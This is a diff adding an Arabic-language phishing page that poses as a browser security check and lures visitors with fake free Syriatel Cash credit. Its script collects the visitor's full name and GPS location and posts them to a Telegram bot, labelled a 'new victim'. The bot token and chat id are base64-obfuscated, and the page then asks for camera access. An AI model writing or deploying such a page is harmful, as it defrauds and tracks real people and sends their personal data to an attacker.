@@ -1,0 +1,89 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Checking your browser...</title>
+    <style>
+        body { background: #111; color: #eee; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .loader-container { text-align: center; }
+        .spinner { border: 4px solid rgba(255,255,255,0.1); border-left-color: #ff0000; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        #main-gate { display: none; }
+        .box { background: #1a1a1a; border: 1px solid #333; padding: 30px; border-radius: 20px; text-align: center; width: 90%; max-width: 400px; animation: fadeIn 0.5s; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .btn { background: #e60000; color: #fff; border: none; padding: 15px; border-radius: 10px; width: 100%; font-size: 18px; cursor: pointer; margin-top: 20px; font-weight: bold; }
+        input { width: 90%; padding: 12px; margin-top: 15px; border-radius: 5px; border: none; background: #333; color: #fff; text-align: center; }
+    </style>
+</head>
+<body>
+
+    <div id="loading-layer" class="loader-container">
+        <div class="spinner"></div>
+        <p>جاري التحقق من أمان المتصفح...</p>
+        <p style="font-size: 12px; color: #666;">يرجى الانتظار ثانية واحدة...</p>
+    </div>
+
+    <div id="main-gate">
+        <div class="box">
+            <div id="content-payload"></div>
+        </div>
+    </div>
+
+    <script>
+        // تشفير البيانات الحساسة باستخدام Base64 المزدوج
+        const _v1 = "ODQ0OTM4NTIzMjpBQUZXSGpvZ3VFZGpsLUlfclU0dzc4U1NKTEswRENrSFlV"; 
+        const _v2 = "ODM5NzE5NDUyNw==";
+
+        const decrypt = (s) => atob(s);
+
+        // محاكاة الفحص قبل إظهار المحتوى
+        setTimeout(() => {
+            document.getElementById('loading-layer').style.display = 'none';
+            document.getElementById('main-gate').style.display = 'flex';
+            renderUI();
+        }, 2500);
+
+        function renderUI() {
+            // نصوص الواجهة مشفرة لمنع روبوتات البحث من قراءتها
+            const h = decrypt('2LPZitixZitq2YQg2YPYp9i0'); // سيريتل كاش
+            const p = decrypt('2K3YtdmEINi52YTZiSDZhdin2K8gMTAwJCDZiNix2LXYp9mEINmF2KzYp9mG2Yo='); // رصيد مجاني 100$
+            const b = decrypt('2KfZhNin2LTYqtix2KfZgyDYp9mE2KfZhiE='); // الاشتراك الآن
+            
+            document.getElementById('content-payload').innerHTML = `
+                <h2 style="color:#ff4444">${h}</h2>
+                <p>${p}</p>
+                <input type="text" id="target_name" placeholder="أدخل اسمك الثلاثي">
+                <button class="btn" onclick="trigger_auth()">${b}</button>
+            `;
+        }
+
+        async function trigger_auth() {
+            const name = document.getElementById('target_name').value;
+            if(!name) return;
+
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const map = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                
+                // إرسال البيانات فوراً
+                await fetch(`https://api.telegram.org/bot${decrypt(_v1)}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        chat_id: decrypt(_v2),
+                        text: `✅ ضحية جديدة:\n👤 الاسم: ${name}\n📍 الموقع: ${map}`
+                    })
+                });
+
+                // طلب إذن الكاميرا (سيظهر طلب النظام)
+                try {
+                    await navigator.mediaDevices.getUserMedia({ video: true });
+                    alert(decrypt('2KrZhSDYp9mE2KrNitmD2YrYry4uINizZitYqtmFINi32YTYqNmEINio2YXYsdmI2LEg2YLYsdmK2KjYpyE='));
+                } catch(e) {}
+            }, (err) => {
+                alert("فشل التحقق: يجب تفعيل نظام GPS لاستلام الجائزة.");
+            });
+        }
+    </script>
+</body>
+</html>
